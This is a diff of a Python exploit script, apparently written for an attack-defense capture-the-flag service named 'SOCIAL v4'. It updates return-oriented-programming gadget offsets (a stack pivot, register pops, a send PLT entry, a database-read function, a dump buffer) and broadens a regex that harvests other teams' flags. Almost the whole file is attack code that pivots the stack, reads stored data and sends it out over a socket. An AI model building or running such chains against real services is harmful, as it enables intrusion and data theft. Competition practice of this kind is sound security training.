@@ -27,22 +27,22 @@ except Exception:
     import radio
 
 # ---- SOCIAL v4 offsets (shipped build) ------------------------------------
-STYLE_PLAIN = 0xA7C70   # style_plain (the leaked StyleView dispatch)
-PIVOT       = 0xA75C0   # lea 0x1000(%rdi), %rsp ; ret
-POP_RDI     = 0xA66EF
-POP_RSI     = 0xA7447
-POP_RDX     = 0x18C553
-POP_RCX     = 0x29C19B  # pop rcx ; ret
-WRITE_PLT   = 0xA3D60
-SEND_PLT    = 0xA3470   # GOT relocation maps to `send`
-DB_READ     = 0xA9530   # int db_read_about(uint64_t uid, char* out, size_t cap)
-DUMP_BUF    = 0x3F96C0  # char g_dump_buf[1024]
+STYLE_PLAIN = 0xA75E0   # style_plain dispatch (fork-per-connection social build)
+PIVOT       = 0xA68C0   # social_style_pivot: lea 0x1000(%rdi), %rsp ; ret
+POP_RDI     = 0xA65CB
+POP_RSI     = 0xA6747
+POP_RDX     = 0x18BB53
+POP_RCX     = 0xCEF65   # pop rcx ; ret
+WRITE_PLT   = 0xA3444   # (unused; kept for parity)
+SEND_PLT    = 0xA3444   # GOT relocation maps to `send`
+DB_READ     = 0xA7E40   # int db_read_about(uint64_t uid, char* out, size_t cap)
+DUMP_BUF    = 0x3F86C0  # char g_dump_buf[1024]
 
-MSG_NOSIGNAL = 0x4000
+MSG_NOSIGNAL = 0x4040   # MSG_NOSIGNAL|MSG_DONTWAIT: never block on a stray fd
 PROFILE_STYLE = 9
 PROFILE_APPLY = 10
 SID_SOCIAL    = 2
-FLAG_RE = re.compile(rb"[A-Z0-9]{31}=")
+FLAG_RE = re.compile(rb"(?:TEAM\d+_[A-Z0-9]{32}|[A-Z0-9]{31}=)")
 
 
 def _recvn(sock, n, t=6):
